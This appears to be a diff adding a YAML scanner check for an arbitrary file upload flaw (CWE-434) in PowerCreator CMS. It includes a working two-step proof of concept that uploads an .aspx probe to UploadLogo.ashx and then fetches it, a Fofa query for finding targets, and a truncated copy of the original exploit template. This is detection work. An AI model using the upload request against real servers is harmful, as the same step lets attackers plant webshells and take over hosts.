@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-5074'
+Name: 'PowerCreator-CMSUploadLogo存在任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/upload/UploadLogo.ashx?fileName=$fn.aspx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+      Content-Type: multipart/form-data; boundary=---------------------------20873900192357278038549710136
+    AdditionalParams: |-
+      $fn = randAlpha(6)
+      $file_content = randAlpha(10)
+    PostData: |-
+      -----------------------------20873900192357278038549710136
+      Content-Disposition: form-data; name="file1"; filename="poc.aspx"
+      Content-Type: application/octet-stream
+
+      <% Response.Write("$file_content"); %>
+      -----------------------------20873900192357278038549710136--
+    Remark: '第一步：UploadLogo 任意文件上传 aspx 探针（语料原版 variables: payload/filename）'
+  - Method: GET
+    Url: '/images/logo/$fn.aspx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+    Remark: '第二步：访问上传落点，回显 $file_content 即判定'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: $file_content
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】PowerCreator-CMSUploadLogo存在任意文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EPowerCreator-CMS UploadLogo存在任意文件上传%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E北京翰博尔信息技术股份有限公司（简称PowerCreator）成立于2003年，是面向全球音视频领域提供软件开发及产品制造的国际化企业。PowerCreator CMS存在任意文件上传漏洞。攻击者可利用该漏洞上传webshell，获得服务器权限。%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E1、Fofa%3Cbr%3E
+  App="PowerCreator-CMS"%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718526479733342.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: powercreatorcms-uploadlogo-upload
+  info:
+   name: PowerCreator CMS UploadLogo存在任意文件上传漏洞
+   author: xxx
+   severity: critical
+  variables:
+   payload: "{{to_lower(rand_base(6))}}"
+   filename: "{{to_lower(rand_base(6))}}"
+  http:
+   - raw:
+   - |
+   POST /upload/UploadLogo.ashx?fileName={{filename}}.aspx HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.1517.3.1 Ddg/17.3.1
+   Connection: close
+   Content-Length: 245
+   Content-Disposition: form-data;name="file1";filename="poc.aspx";
+   Content-Type: multipart/form-data; boundary=---------------------------20873900192357278038549710136
+   Accept-Encoding: gzip, deflate
+   -----------------------------20873900192357278038549710136
+   Content-D
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6812）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106812
+  https://www.yuque.com/lemonlove7/wiki/zb2wfeci9zgd9ixv
+  https://www.yuque.com/lemonlove7/wiki/zb2wfeci9zgd9ixv%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718526479733342.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PowerCreator-CMSUploadLogo存在任意文件上传
+    Description: |
+      【语料描述】PowerCreator-CMSUploadLogo存在任意文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EPowerCreator-CMS UploadLogo存在任意文件上传%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E北京翰博尔信息技术股份有限公司（简称PowerCreator）成立于2003年，是面向全球音视频领域提供软件开发及产品制造的国际化企业。PowerCreator CMS存在任意文件上传漏洞。攻击者可利用该漏洞上传webshell，获得服务器权限。%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E1、Fofa%3Cbr%3E
+      App="PowerCreator-CMS"%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718526479733342.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: powercreatorcms-uploadlogo-upload
+      info:
+       name: PowerCreator CMS UploadLogo存在任意文件上传漏洞
+       author: xxx
+       severity: critical
+      variables:
+       payload: "{{to_lower(rand_base(6))}}"
+       filename: "{{to_lower(rand_base(6))}}"
+      http:
+       - raw:
+       - |
+       POST /upload/UploadLogo.ashx?fileName={{filename}}.aspx HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.1517.3.1 Ddg/17.3.1
+       Connection: close
+       Content-Length: 245
+       Content-Disposition: form-data;name="file1";filename="poc.aspx";
+       Content-Type: multipart/form-data; boundary=---------------------------20873900192357278038549710136
+       Accept-Encoding: gzip, deflate
+       -----------------------------20873900192357278038549710136
+       Content-D
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6812）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6812)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6812). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
